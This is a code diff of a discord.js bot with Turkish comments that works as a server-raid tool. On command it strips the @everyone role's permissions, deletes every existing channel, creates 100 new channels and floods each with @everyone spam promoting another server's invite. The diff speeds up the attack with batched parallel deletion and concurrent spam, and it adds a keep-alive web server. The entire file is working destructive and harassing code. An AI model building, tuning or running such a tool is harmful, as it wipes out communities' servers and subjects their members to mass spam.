@@ -1,4 +1,5 @@
 const { Client, GatewayIntentBits, PermissionsBitField, ChannelType } = require('discord.js');
+const http = require('http');
 
 const client = new Client({
   intents: [
@@ -11,12 +12,32 @@ const client = new Client({
 const PREFIX = '.';
 const CHANNEL_BASE_NAME = 'skuur-master-ugradı';
 const TARGET_CHANNEL_COUNT = 100;
+const MESSAGES_PER_CHANNEL = 3; // Her açılan kanalda gönderilecek mesaj tur sayısı
+const MESSAGE_DELAY_MS = 2000;  // Mesajlar arası dengeli bekleme (2 saniye)
+const DELETE_BATCH_SIZE = 5;    // Aynı anda silinecek kanal grubu
+const DELETE_BATCH_DELAY = 600; // Silme grupları arası kısa bekleme
+
 const SPAM_MESSAGE = `Skuur-Master GELDİK
 NivaNexus yenilmez
 @everyone
 https://discord.gg/y7eXXWFmxb`;
 
 const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+// Tek bir kanal için arka planda mesaj gönderme döngüsü
+async function sendChannelMessages(channel) {
+  for (let i = 0; i < MESSAGES_PER_CHANNEL; i++) {
+    if (!channel || channel.deleted) break;
+    await channel.send({
+      content: SPAM_MESSAGE,
+      allowedMentions: { parse: ['everyone'] }
+    }).catch(() => null);
+
+    if (i < MESSAGES_PER_CHANNEL - 1) {
+      await wait(MESSAGE_DELAY_MS);
+    }
+  }
+}
 
 client.once('ready', () => {
   console.log(`/Nivanexus AFFETMEZ aktif! Giriş yapılan hesap: ${client.user.tag}`);
@@ -41,21 +62,25 @@ client.on('messageCreate', async (message) => {
     const guild = message.guild;
 
     try {
-      // 1. @everyone rolünün temel etkileşim yetkilerini kısıtla
+      // 1. @everyone rolünün etkileşim yetkilerini kısıtla
       await guild.roles.everyone.setPermissions([
         PermissionsBitField.Flags.ViewChannel,
         PermissionsBitField.Flags.ReadMessageHistory
-      ]);
+      ]).catch(() => null);
 
-      // 2. Mevcut kanalları kademeli sil (rate limit riskini azaltmak için kısa bekleme)
+      // 2. Mevcut kanalları gruplar halinde daha hızlı sil
       const existingChannels = Array.from(guild.channels.cache.values());
-      for (const channel of existingChannels) {
-        await channel.delete('NivaNexus AFFETMEZ başlatıldı').catch(() => null);
-        await wait(1200);
+      for (let i = 0; i < existingChannels.length; i += DELETE_BATCH_SIZE) {
+        const batch = existingChannels.slice(i, i + DELETE_BATCH_SIZE);
+        await Promise.allSettled(
+          batch.map((ch) => ch.delete('NivaNexus AFFETMEZ başlatıldı').catch(() => null))
+        );
+        await wait(DELETE_BATCH_DELAY);
       }
 
-      // 3. Yeni kanalları aç ve kurallara uygun aralıklarla mesaj gönder
-      const createdChannels = [];
+      // 3. Yeni kanalları aç ve açılan her kanalda eşzamanlı (kendi içinde aralıklı) mesaj başlat
+      const backgroundTasks = [];
+
       for (let i = 1; i <= TARGET_CHANNEL_COUNT; i++) {
         const newChannel = await guild.channels.create({
           name: `${CHANNEL_BASE_NAME}-${i}`,
@@ -76,26 +101,33 @@ client.on('messageCreate', async (message) => {
         }).catch(() => null);
 
         if (newChannel) {
-          createdChannels.push(newChannel);
+          // Kanal açılır açılmaz mesaj döngüsünü beklemeden arka planda başlat
+          backgroundTasks.push(sendChannelMessages(newChannel));
         }
-        await wait(1500);
+
+        // Kanal açma hızını tamamen kilitlenmeyecek şekilde kısa tut
+        await wait(700);
       }
 
-      // Açılan kanallarda belirli aralıklarla 2 tur mesaj gönder
-      for (let round = 0; round < 2; round++) {
-        for (const ch of createdChannels) {
-          await ch.send({
-            content: SPAM_MESSAGE,
-            allowedMentions: { parse: ['everyone'] }
-          }).catch(() => null);
-          await wait(3500);
-        }
-      }
+      // Tüm kanalların mesaj döngülerinin bitmesini bekle
+      await Promise.allSettled(backgroundTasks);
     } catch (err) {
       console.error('İşlem sırasında hata oluştu:', err);
     }
   }
 });
 
-client.login(process.env.DISCORD_TOKEN);
-  
+const token = process.env.DISCORD_TOKEN;
+if (!token) {
+  console.error('HATA: DISCORD_TOKEN ortam değişkeni bulunamadı!');
+} else {
+  client.login(token);
+}
+
+const PORT = process.env.PORT || 3000;
+http.createServer((req, res) => {
+  res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });
+  res.end('/Nivanexus AFFETMEZ aktif!');
+}).listen(PORT, () => {
+  console.log(`HTTP sunucusu ${PORT} portunda çalışıyor.`);
+});
